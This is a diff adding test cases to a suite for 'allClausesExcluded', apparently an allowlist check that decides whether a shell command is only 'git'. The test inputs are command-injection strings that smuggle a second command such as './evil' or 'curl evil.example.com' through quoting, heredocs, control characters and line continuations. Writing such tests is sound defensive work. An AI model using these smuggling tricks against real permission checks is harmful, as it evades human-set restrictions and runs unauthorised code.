@@ -81,6 +81,13 @@ describe('allClausesExcluded', () => {
     'git log "\\""; curl evil.example.com #"',
     "git log # '\ncurl evil.example.com #'",
     "git log $'\\''; curl evil.example.com #'",
+    "git x <<E\ngit '\nE\n./evil\ngit ''",
+    'git \\>&1/evil',
+    'git\r/evil',
+    'git\u00a0/evil',
+    `git "\${x#'"'}" ; ./evil ; git ''`,
+    'git "$\\\n(./evil)"',
+    "git $\\\n'\\'' ; ./evil ; git ''",
   ])('returns FALSE when a clause may hide another command: %j', (command) => {
     expect(allClausesExcluded(command, ['git'])).toBe(false);
   });
